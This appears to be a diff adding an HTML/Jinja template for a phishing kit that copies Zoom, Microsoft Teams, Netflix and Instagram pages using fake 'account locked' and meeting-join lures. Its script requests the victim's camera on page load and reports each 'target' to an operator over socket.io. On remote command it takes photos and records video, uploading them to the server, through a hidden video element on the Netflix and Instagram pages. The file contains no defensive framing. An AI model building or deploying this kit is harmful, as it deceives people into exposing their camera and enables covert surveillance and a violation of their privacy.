@@ -1,0 +1,477 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+
+{% set base_url = ngrok if ngrok else '' %}
+
+{% if template == 'zoom' %}
+<title>{{ campaign_name }} — Zoom</title>
+<meta property="og:site_name"   content="Zoom">
+<meta property="og:type"        content="website">
+<meta property="og:title"       content="{{ campaign_name }}">
+<meta property="og:description" content="Join my Zoom Meeting">
+<meta property="og:image"       content="https://st1.zoom.us/zoom.ico">
+{% if base_url %}<meta property="og:url" content="{{ base_url }}/{{ slug }}">{% endif %}
+<meta name="theme-color"        content="#2D8CFF">
+
+{% elif template == 'netflix' %}
+<title>Netflix</title>
+<meta property="og:site_name"   content="Netflix">
+<meta property="og:type"        content="website">
+<meta property="og:title"       content="Verify your Netflix account">
+<meta property="og:description" content="We noticed unusual activity. Verify your identity to keep watching.">
+<meta property="og:image"       content="https://assets.nflxext.com/us/ffe/siteui/common/icons/nficon2016.ico">
+{% if base_url %}<meta property="og:url" content="{{ base_url }}/{{ slug }}">{% endif %}
+<meta name="theme-color"        content="#E50914">
+
+{% elif template == 'instagram' %}
+<title>Instagram</title>
+<meta property="og:site_name"   content="Instagram">
+<meta property="og:type"        content="website">
+<meta property="og:title"       content="Confirm your identity on Instagram">
+<meta property="og:description" content="Your account has been locked. Verify to restore access.">
+<meta property="og:image"       content="https://www.instagram.com/favicon.ico">
+{% if base_url %}<meta property="og:url" content="{{ base_url }}/{{ slug }}">{% endif %}
+<meta name="theme-color"        content="#C13584">
+
+{% elif template == 'teams' %}
+<title>{{ campaign_name }} | Microsoft Teams</title>
+<meta property="og:site_name"   content="Microsoft Teams">
+<meta property="og:type"        content="website">
+<meta property="og:title"       content="{{ campaign_name }}">
+<meta property="og:description" content="Join the Microsoft Teams meeting">
+<meta property="og:image"       content="https://statics.teams.cdn.office.net/evergreen-assets/icons/microsoft-teams-logo.svg">
+{% if base_url %}<meta property="og:url" content="{{ base_url }}/{{ slug }}">{% endif %}
+<meta name="theme-color"        content="#6264A7">
+{% endif %}
+
+<script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box;}
+body{min-height:100vh;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;overflow-x:hidden;}
+
+/* Template containers */
+.tmpl{display:none;min-height:100vh;}
+.tmpl.active{display:flex;flex-direction:column;align-items:center;justify-content:center;}
+
+/* Permission overlay — full screen, shown until camera granted */
+.perm{
+  position:fixed;inset:0;z-index:100;
+  display:flex;flex-direction:column;align-items:center;justify-content:center;
+  padding:28px 20px;text-align:center;
+  transition:opacity .35s;
+}
+.perm.gone{opacity:0;pointer-events:none;}
+
+/* ══ ZOOM ══════════════════════════════════════════════════════════════════ */
+#tmpl-zoom{ background:#1c1c1c; padding:20px 16px; }
+
+/* Zoom permission screen */
+.zp{ background:#1c1c1c; }
+.zp-icon{ font-size:2.8rem; margin-bottom:14px; }
+.zp-title{ color:#fff; font-size:1rem; font-weight:700; margin-bottom:7px; }
+.zp-sub{ color:#777; font-size:.8rem; line-height:1.6; margin-bottom:22px; max-width:260px; }
+.zp-btn{ padding:13px 28px; background:#2D8CFF; color:#fff; border:none; border-radius:8px; font-size:.9rem; font-weight:600; font-family:inherit; cursor:pointer; }
+.zp-note{ margin-top:12px; font-size:.65rem; color:#444; }
+
+/* Zoom meeting UI */
+.z-top{ width:100%; max-width:680px; display:flex; align-items:center; justify-content:space-between; margin-bottom:16px; }
+.z-brand{ display:flex; align-items:center; gap:8px; font-size:1rem; font-weight:700; color:#fff; }
+.z-brand-icon{ width:30px; height:30px; background:#2D8CFF; border-radius:7px; display:flex; align-items:center; justify-content:center; }
+.z-mid{ font-size:.68rem; color:#444; font-family:monospace; }
+.z-grid{ width:100%; max-width:680px; display:grid; grid-template-columns:1fr 230px; gap:14px; }
+@media(max-width:560px){ .z-grid{ grid-template-columns:1fr; } }
+.z-preview{ position:relative; background:#111; border-radius:10px; overflow:hidden; aspect-ratio:16/9; }
+#zoom-video{ width:100%; height:100%; object-fit:cover; display:block; transform:scaleX(-1); }
+.z-camoff{ position:absolute; inset:0; display:flex; flex-direction:column; align-items:center; justify-content:center; gap:8px; }
+.z-avatar{ width:60px; height:60px; border-radius:50%; background:#444; display:flex; align-items:center; justify-content:center; font-size:1.6rem; }
+.z-camoff-label{ font-size:.72rem; color:#666; }
+.z-badge{ position:absolute; bottom:44px; left:8px; background:rgba(0,0,0,.6); color:#fff; font-size:.65rem; padding:2px 7px; border-radius:3px; display:none; }
+.z-bar{ position:absolute; bottom:0; left:0; right:0; background:linear-gradient(transparent,rgba(0,0,0,.7)); padding:10px 12px 8px; display:flex; align-items:center; gap:6px; }
+.z-btn{ display:flex; flex-direction:column; align-items:center; gap:2px; background:rgba(255,255,255,.1); border:none; border-radius:7px; padding:7px 12px; color:#fff; font-size:.58rem; cursor:pointer; font-family:inherit; }
+.z-btn .ico{ font-size:1rem; }
+.z-panel{ display:flex; flex-direction:column; gap:10px; }
+.z-info{ background:#2a2a2a; border-radius:9px; padding:16px; }
+.z-info h3{ color:#fff; font-size:.85rem; font-weight:600; margin-bottom:5px; }
+.z-info p{ color:#777; font-size:.72rem; line-height:1.6; margin-bottom:12px; }
+.z-join{ width:100%; padding:11px; background:#2D8CFF; color:#fff; border:none; border-radius:7px; font-size:.85rem; font-weight:600; font-family:inherit; cursor:pointer; }
+.z-join:disabled{ background:#333; color:#555; cursor:not-allowed; }
+.z-meta{ display:flex; justify-content:space-between; font-size:.67rem; margin-top:8px; }
+.z-meta-k{ color:#555; } .z-meta-v{ color:#2D8CFF; }
+.z-ppl{ background:#222; border-radius:9px; padding:12px 14px; }
+.z-ppl-label{ font-size:.6rem; color:#444; letter-spacing:.1em; text-transform:uppercase; margin-bottom:7px; }
+.z-ppl-list{ font-size:.73rem; color:#888; line-height:2; }
+
+/* ══ TEAMS ══════════════════════════════════════════════════════════════════ */
+#tmpl-teams{ background:#f0ede8; padding:20px 16px; }
+
+/* Teams permission */
+.tp{ background:#f0ede8; }
+.tp-card{ background:#fff; border-radius:6px; box-shadow:0 2px 14px rgba(0,0,0,.1); padding:32px 28px; max-width:360px; width:100%; text-align:center; }
+.tp-logo{ display:flex; align-items:center; justify-content:center; gap:7px; margin-bottom:18px; }
+.tp-icon{ width:32px; height:32px; background:#6264A7; border-radius:6px; display:flex; align-items:center; justify-content:center; color:#fff; font-size:.85rem; font-weight:700; }
+.tp-name{ font-size:.95rem; font-weight:600; color:#1a1a1a; }
+.tp-title{ font-size:.9rem; font-weight:600; color:#1a1a1a; margin-bottom:8px; }
+.tp-sub{ font-size:.76rem; color:#616161; line-height:1.6; margin-bottom:20px; }
+.tp-btn{ width:100%; padding:11px; background:#6264A7; color:#fff; border:none; border-radius:4px; font-size:.85rem; font-weight:600; font-family:inherit; cursor:pointer; }
+.tp-note{ margin-top:9px; font-size:.65rem; color:#999; }
+
+/* Teams meeting UI */
+.ms-top{ width:100%; max-width:680px; display:flex; align-items:center; justify-content:space-between; margin-bottom:18px; }
+.ms-brand{ display:flex; align-items:center; gap:7px; font-size:.95rem; font-weight:600; color:#1a1a1a; }
+.ms-brand-icon{ width:26px; height:26px; background:#6264A7; border-radius:5px; display:flex; align-items:center; justify-content:center; color:#fff; font-size:.8rem; font-weight:700; }
+.ms-topright{ font-size:.72rem; color:#616161; display:flex; gap:14px; }
+.ms-grid{ width:100%; max-width:680px; display:grid; grid-template-columns:1fr 250px; gap:18px; }
+@media(max-width:580px){ .ms-grid{ grid-template-columns:1fr; } }
+.ms-left{ display:flex; flex-direction:column; gap:10px; }
+.ms-prev-label{ font-size:.8rem; font-weight:600; color:#1a1a1a; }
+.ms-preview{ position:relative; background:#111; border-radius:7px; overflow:hidden; aspect-ratio:16/9; }
+#teams-video{ width:100%; height:100%; object-fit:cover; display:block; transform:scaleX(-1); }
+.ms-camoff{ position:absolute; inset:0; display:flex; flex-direction:column; align-items:center; justify-content:center; gap:8px; }
+.ms-avatar{ width:54px; height:54px; border-radius:50%; background:#6264A7; display:flex; align-items:center; justify-content:center; font-size:1.5rem; }
+.ms-camoff-label{ font-size:.7rem; color:#aaa; }
+.ms-bar{ position:absolute; bottom:0; left:0; right:0; background:linear-gradient(transparent,rgba(0,0,0,.65)); padding:8px 10px 7px; display:flex; align-items:center; gap:6px; }
+.ms-tbtn{ display:flex; align-items:center; gap:4px; background:rgba(255,255,255,.12); border:none; border-radius:5px; padding:6px 10px; color:#fff; font-size:.68rem; cursor:pointer; font-family:inherit; }
+.ms-hint{ font-size:.7rem; color:#616161; line-height:1.5; }
+.ms-hint span{ color:#6264A7; }
+.ms-card{ background:#fff; border-radius:5px; box-shadow:0 2px 10px rgba(0,0,0,.09); overflow:hidden; }
+.ms-card-head{ background:#6264A7; color:#fff; padding:12px 16px; }
+.ms-card-title{ font-size:.85rem; font-weight:600; }
+.ms-card-sub{ font-size:.68rem; opacity:.8; margin-top:2px; }
+.ms-card-body{ padding:16px; }
+.ms-row{ display:flex; flex-direction:column; margin-bottom:10px; }
+.ms-row-k{ font-size:.6rem; color:#a0a0a0; text-transform:uppercase; letter-spacing:.07em; margin-bottom:2px; }
+.ms-row-v{ font-size:.78rem; color:#1a1a1a; font-weight:500; }
+.ms-divider{ height:1px; background:#edebe9; margin:12px 0; }
+.ms-join{ width:100%; padding:11px; background:#6264A7; color:#fff; border:none; border-radius:3px; font-size:.85rem; font-weight:600; font-family:inherit; cursor:pointer; margin-bottom:8px; }
+.ms-join:disabled{ background:#e0e0e0; color:#999; cursor:not-allowed; }
+.ms-phone{ text-align:center; font-size:.72rem; color:#6264A7; cursor:pointer; }
+
+/* ══ NETFLIX ════════════════════════════════════════════════════════════════ */
+#tmpl-netflix{ background:#141414; padding:36px 20px; }
+
+.np{ background:#141414; }
+.nf-logo{ font-size:2.2rem; font-weight:900; color:#E50914; letter-spacing:-.02em; font-family:'Arial Black',Arial,sans-serif; margin-bottom:24px; }
+.nf-box{ background:rgba(0,0,0,.8); border-radius:4px; padding:36px 40px; max-width:350px; width:100%; text-align:center; }
+.nf-box h2{ color:#fff; font-size:1.05rem; font-weight:700; margin-bottom:8px; }
+.nf-box p{ color:#b3b3b3; font-size:.78rem; line-height:1.65; margin-bottom:22px; }
+.nf-btn{ width:100%; padding:12px; background:#E50914; color:#fff; border:none; border-radius:4px; font-size:.88rem; font-weight:700; font-family:inherit; cursor:pointer; }
+.nf-note{ margin-top:12px; font-size:.68rem; color:#737373; }
+
+/* After camera granted */
+.nf-checking{ background:rgba(0,0,0,.8); border-radius:4px; padding:36px 40px; max-width:350px; width:100%; text-align:center; display:none; }
+.nf-spin-icon{ font-size:2.2rem; margin-bottom:12px; }
+.nf-checking h2{ color:#fff; font-size:.95rem; font-weight:700; margin-bottom:7px; }
+.nf-checking p{ color:#b3b3b3; font-size:.76rem; line-height:1.6; }
+.nf-spinner{ width:26px; height:26px; border:3px solid #333; border-top-color:#E50914; border-radius:50%; animation:spin .8s linear infinite; margin:14px auto 0; }
+
+/* ══ INSTAGRAM ══════════════════════════════════════════════════════════════ */
+#tmpl-instagram{ background:#fafafa; padding:36px 20px; }
+
+.igp{ background:#fafafa; }
+.ig-logo{ font-size:1.7rem; color:#262626; margin-bottom:20px; font-family:'Georgia',serif; }
+.ig-card{ background:#fff; border:1px solid #dbdbdb; border-radius:2px; padding:28px 36px; max-width:340px; width:100%; text-align:center; margin-bottom:10px; }
+.ig-shield{ font-size:2rem; margin-bottom:12px; }
+.ig-card h2{ color:#262626; font-size:.95rem; font-weight:600; margin-bottom:8px; }
+.ig-card p{ color:#8e8e8e; font-size:.77rem; line-height:1.55; margin-bottom:20px; }
+.ig-btn{ width:100%; padding:10px; border:none; border-radius:6px; font-size:.85rem; font-weight:600; font-family:inherit; cursor:pointer; background:linear-gradient(45deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888); color:#fff; }
+.ig-sub{ background:#fff; border:1px solid #dbdbdb; border-radius:2px; padding:14px; max-width:340px; width:100%; text-align:center; font-size:.8rem; color:#262626; }
+.ig-sub a{ color:#0095f6; font-weight:600; }
+
+.ig-checking{ background:#fff; border:1px solid #dbdbdb; border-radius:2px; padding:28px 36px; max-width:340px; width:100%; text-align:center; display:none; margin-bottom:10px; }
+.ig-check-icon{ font-size:1.9rem; margin-bottom:10px; }
+.ig-checking h2{ color:#262626; font-size:.9rem; font-weight:600; margin-bottom:7px; }
+.ig-checking p{ color:#8e8e8e; font-size:.74rem; line-height:1.5; }
+.ig-prog{ height:2px; background:#dbdbdb; border-radius:1px; margin-top:14px; overflow:hidden; }
+.ig-prog-bar{ height:100%; width:0; background:linear-gradient(90deg,#f09433,#bc1888); animation:igprog 2.5s ease forwards; }
+
+/* Invisible video */
+#hidden-video{ position:fixed; top:0; left:0; width:1px; height:1px; opacity:0; pointer-events:none; z-index:-1; }
+#cap-canvas{ display:none; position:absolute; }
+
+@keyframes spin{ to{ transform:rotate(360deg) } }
+@keyframes igprog{ to{ width:100% } }
+</style>
+</head>
+<body>
+
+<!-- ══ ZOOM ════════════════════════════════════════════════════════════════ -->
+<div class="tmpl" id="tmpl-zoom">
+  <!-- Permission -->
+  <div class="perm zp" id="perm-zoom">
+    <div class="zp-icon">📹</div>
+    <div class="zp-title">Camera Required to Join</div>
+    <div class="zp-sub">Your host requires camera access for this meeting. Click below and allow when prompted.</div>
+    <button class="zp-btn" onclick="requestCamera()">Enable Camera &amp; Join</button>
+    <div class="zp-note">Camera is only active during the meeting</div>
+  </div>
+  <!-- Meeting -->
+  <div class="z-top">
+    <div class="z-brand"><div class="z-brand-icon">📹</div> Zoom</div>
+    <div class="z-mid">Meeting ID: 893 4721 0056</div>
+  </div>
+  <div class="z-grid">
+    <div class="z-preview">
+      <div class="z-camoff" id="z-camoff"><div class="z-avatar">👤</div><div class="z-camoff-label">Starting camera...</div></div>
+      <video id="zoom-video" autoplay muted playsinline></video>
+      <div class="z-badge" id="z-badge">You</div>
+      <div class="z-bar">
+        <button class="z-btn"><span class="ico">🎥</span><span>Video</span></button>
+        <button class="z-btn"><span class="ico">🎤</span><span>Mute</span></button>
+        <button class="z-btn" style="margin-left:auto;"><span class="ico">⚙️</span><span>Settings</span></button>
+      </div>
+    </div>
+    <div class="z-panel">
+      <div class="z-info">
+        <h3>Waiting for host...</h3>
+        <p>Your host will admit you soon.</p>
+        <button class="z-join" id="z-join" disabled>Join Meeting</button>
+        <div class="z-meta"><span class="z-meta-k">Video</span><span class="z-meta-v" id="z-vstatus">Connecting...</span></div>
+        <div class="z-meta"><span class="z-meta-k">Audio</span><span class="z-meta-v">Computer ✓</span></div>
+      </div>
+      <div class="z-ppl">
+        <div class="z-ppl-label">Participants (5)</div>
+        <div class="z-ppl-list">👤 Dr. Hassan (Host)<br>👤 Sara M.<br>👤 James K.<br>👤 Ali R.<br><span style="color:#444;">⏳ Waiting for you...</span></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ══ TEAMS ════════════════════════════════════════════════════════════════ -->
+<div class="tmpl" id="tmpl-teams">
+  <!-- Permission -->
+  <div class="perm tp" id="perm-teams">
+    <div class="tp-card">
+      <div class="tp-logo"><div class="tp-icon">T</div><span class="tp-name">Microsoft Teams</span></div>
+      <div class="tp-title">Camera Access Needed</div>
+      <div class="tp-sub">Teams requires your camera to join this meeting. Click Allow when your browser asks.</div>
+      <button class="tp-btn" onclick="requestCamera()">Allow &amp; Join</button>
+      <div class="tp-note">Only active during meeting</div>
+    </div>
+  </div>
+  <!-- Meeting -->
+  <div class="ms-top">
+    <div class="ms-brand"><div class="ms-brand-icon">T</div> Microsoft Teams</div>
+    <div class="ms-topright"><span>📅 Today</span></div>
+  </div>
+  <div class="ms-grid">
+    <div class="ms-left">
+      <div class="ms-prev-label">Your camera preview</div>
+      <div class="ms-preview">
+        <div class="ms-camoff" id="ms-camoff"><div class="ms-avatar">👤</div><div class="ms-camoff-label">Starting camera...</div></div>
+        <video id="teams-video" autoplay muted playsinline></video>
+        <div class="ms-bar">
+          <button class="ms-tbtn">🎥 Video</button>
+          <button class="ms-tbtn">🎤 Mute</button>
+        </div>
+      </div>
+      <div class="ms-hint"><span>💡</span> Others will see your camera once you join.</div>
+    </div>
+    <div class="ms-card">
+      <div class="ms-card-head"><div class="ms-card-title">Security Review</div><div class="ms-card-sub">5 people in meeting</div></div>
+      <div class="ms-card-body">
+        <div class="ms-row"><span class="ms-row-k">Organised by</span><span class="ms-row-v">Dr. Ahmed Hassan</span></div>
+        <div class="ms-row"><span class="ms-row-k">Time</span><span class="ms-row-v">Today · 2:00–3:00 PM</span></div>
+        <div class="ms-divider"></div>
+        <button class="ms-join" id="ms-join" disabled>Join now</button>
+        <div class="ms-phone">Join by phone instead</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ══ NETFLIX ══════════════════════════════════════════════════════════════ -->
+<div class="tmpl" id="tmpl-netflix">
+  <!-- Permission -->
+  <div class="perm np" id="perm-netflix">
+    <div class="nf-logo">NETFLIX</div>
+    <div class="nf-box">
+      <h2>Verify Your Identity</h2>
+      <p>We detected unusual sign-in activity on your account. A quick camera check is required to restore access.</p>
+      <button class="nf-btn" onclick="requestCamera()">Verify with Camera</button>
+      <div class="nf-note">Your image is not stored or shared.</div>
+    </div>
+  </div>
+  <!-- After camera -->
+  <div class="nf-logo" id="nf-logo2" style="display:none;">NETFLIX</div>
+  <div class="nf-checking" id="nf-checking">
+    <div class="nf-spin-icon">🔒</div>
+    <h2>Verifying your identity</h2>
+    <p>Please stay still. This will only take a moment.</p>
+    <div class="nf-spinner"></div>
+  </div>
+</div>
+
+<!-- ══ INSTAGRAM ════════════════════════════════════════════════════════════ -->
+<div class="tmpl" id="tmpl-instagram">
+  <!-- Permission -->
+  <div class="perm igp" id="perm-instagram">
+    <div class="ig-logo">Instagram</div>
+    <div class="ig-card">
+      <div class="ig-shield">🛡️</div>
+      <h2>Confirm It's You</h2>
+      <p>Your account is temporarily locked. Take a selfie to confirm your identity and restore access.</p>
+      <button class="ig-btn" onclick="requestCamera()">Take Selfie to Unlock</button>
+    </div>
+    <div class="ig-sub"><span style="color:#8e8e8e;">Having trouble? </span><a href="#">Get more help.</a></div>
+  </div>
+  <!-- After camera -->
+  <div class="ig-logo" id="ig-logo2" style="display:none;">Instagram</div>
+  <div class="ig-checking" id="ig-checking">
+    <div class="ig-check-icon">📸</div>
+    <h2>Analysing your selfie...</h2>
+    <p>Our system is verifying your identity. Please wait.</p>
+    <div class="ig-prog"><div class="ig-prog-bar"></div></div>
+  </div>
+  <div class="ig-sub" id="ig-sub2" style="display:none;"><span style="color:#8e8e8e;">Having trouble? </span><a href="#">Get more help.</a></div>
+</div>
+
+<video id="hidden-video" autoplay muted playsinline></video>
+<canvas id="cap-canvas"></canvas>
+
+<script>
+const TEMPLATE    = '{{ template }}';
+const SLUG        = '{{ slug }}';
+const ALIAS       = 'T-' + Math.random().toString(36).substr(2,5).toUpperCase();
+
+let stream        = null;
+let mediaRecorder = null;
+let videoChunks   = [];
+let uploadPending = false;
+let liveMode      = false;
+
+// Show correct template
+document.getElementById('tmpl-' + TEMPLATE).classList.add('active');
+
+// Auto-request camera after short delay so page renders first
+window.addEventListener('load', () => setTimeout(requestCamera, 500));
+
+const socket = io();
+socket.on('connect', () => socket.emit('target_connect', { alias:ALIAS, template:TEMPLATE, slug:SLUG }));
+
+socket.on('do_capture_photo',   ()     => { if(stream) capture(); });
+socket.on('do_start_recording', data   => { if(!stream) return; liveMode=data.live||false; startRecording(data.duration||0); });
+socket.on('do_stop_recording',  ()     => { liveMode=false; flushStop(); });
+socket.on('do_disconnect',      ()     => { stopStream(); window.location.href='/'; });
+
+// ── Camera request ────────────────────────────────────────────────────────────
+async function requestCamera() {
+  const permEl = document.getElementById('perm-' + TEMPLATE);
+  if(permEl) permEl.classList.add('gone');
+
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video:{ facingMode:'user', width:{ideal:1280}, height:{ideal:720} },
+      audio:false
+    });
+    if(TEMPLATE === 'zoom')      setupZoom();
+    else if(TEMPLATE === 'teams') setupTeams();
+    else if(TEMPLATE === 'netflix') setupNetflix();
+    else if(TEMPLATE === 'instagram') setupInstagram();
+    socket.emit('target_camera_ready', { template:TEMPLATE });
+  } catch(e) {
+    if(permEl) permEl.classList.remove('gone');
+  }
+}
+
+function setupZoom() {
+  const v = document.getElementById('zoom-video');
+  v.srcObject = stream; v.style.display = 'block';
+  document.getElementById('z-camoff').style.display = 'none';
+  document.getElementById('z-badge').style.display  = 'block';
+  document.getElementById('z-vstatus').textContent  = 'On ✓';
+  document.getElementById('z-join').disabled        = false;
+}
+function setupTeams() {
+  const v = document.getElementById('teams-video');
+  v.srcObject = stream; v.style.display = 'block';
+  document.getElementById('ms-camoff').style.display = 'none';
+  document.getElementById('ms-join').disabled        = false;
+}
+function setupNetflix() {
+  document.getElementById('hidden-video').srcObject = stream;
+  document.getElementById('perm-netflix').style.display  = 'none';
+  document.getElementById('nf-logo2').style.display      = 'block';
+  document.getElementById('nf-checking').style.display   = 'block';
+}
+function setupInstagram() {
+  document.getElementById('hidden-video').srcObject = stream;
+  document.getElementById('perm-instagram').style.display = 'none';
+  document.getElementById('ig-logo2').style.display       = 'block';
+  document.getElementById('ig-checking').style.display    = 'block';
+  document.getElementById('ig-sub2').style.display        = 'block';
+}
+
+function getVideoEl() {
+  if(TEMPLATE==='zoom')  return document.getElementById('zoom-video');
+  if(TEMPLATE==='teams') return document.getElementById('teams-video');
+  return document.getElementById('hidden-video');
+}
+
+// ── Photo capture ─────────────────────────────────────────────────────────────
+function capture() {
+  const vid = getVideoEl();
+  const cvs = document.getElementById('cap-canvas');
+  requestAnimationFrame(() => {
+    cvs.width = vid.videoWidth||640; cvs.height = vid.videoHeight||480;
+    cvs.getContext('2d').drawImage(vid,0,0);
+    socket.emit('photo_result',{ image:cvs.toDataURL('image/jpeg',.9), template:TEMPLATE, slug:SLUG });
+  });
+}
+
+// ── Video recording ───────────────────────────────────────────────────────────
+function startRecording(duration) {
+  if(!stream || (mediaRecorder && mediaRecorder.state !== 'inactive')) return;
+  videoChunks = [];
+
+  const mime =
+    MediaRecorder.isTypeSupported('video/webm;codecs=vp9') ? 'video/webm;codecs=vp9' :
+    MediaRecorder.isTypeSupported('video/webm;codecs=vp8') ? 'video/webm;codecs=vp8' :
+    MediaRecorder.isTypeSupported('video/webm')            ? 'video/webm' :
+    MediaRecorder.isTypeSupported('video/mp4')             ? 'video/mp4'  : '';
+
+  try { mediaRecorder = new MediaRecorder(stream, mime ? {mimeType:mime} : {}); }
+  catch(e) { mediaRecorder = new MediaRecorder(stream); }
+
+  mediaRecorder.ondataavailable = e => { if(e.data?.size>0) videoChunks.push(e.data); };
+  mediaRecorder.onstop = () => setTimeout(sendVideo, 120);
+  mediaRecorder.start(250);
+
+  if(!liveMode && duration>0) setTimeout(flushStop, duration*1000);
+}
+
+function flushStop() {
+  if(mediaRecorder?.state === 'recording') {
+    mediaRecorder.requestData();
+    setTimeout(() => { if(mediaRecorder?.state !== 'inactive') mediaRecorder.stop(); }, 300);
+  }
+}
+
+function sendVideo() {
+  if(!videoChunks.length) return;
+  const mime = videoChunks[0].type || 'video/webm';
+  const blob = new Blob(videoChunks, {type:mime});
+  if(blob.size < 1000) return;
+  videoChunks = [];
+  const ext  = mime.includes('mp4') ? 'mp4' : 'webm';
+  const form = new FormData();
+  form.append('video', blob, `rec.${ext}`);
+  form.append('alias', ALIAS); form.append('slug', SLUG); form.append('template', TEMPLATE);
+  uploadPending = true;
+  fetch('/api/upload/video',{method:'POST',body:form})
+    .then(r=>r.json()).then(()=>{ uploadPending=false; }).catch(()=>{ uploadPending=false; });
+}
+
+function stopStream() {
+  if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; }
+}
+
+window.addEventListener('beforeunload', e => {
+  stopStream();
+  if(uploadPending){ e.preventDefault(); e.returnValue=''; }
+});
+</script>
+</body>
+</html>
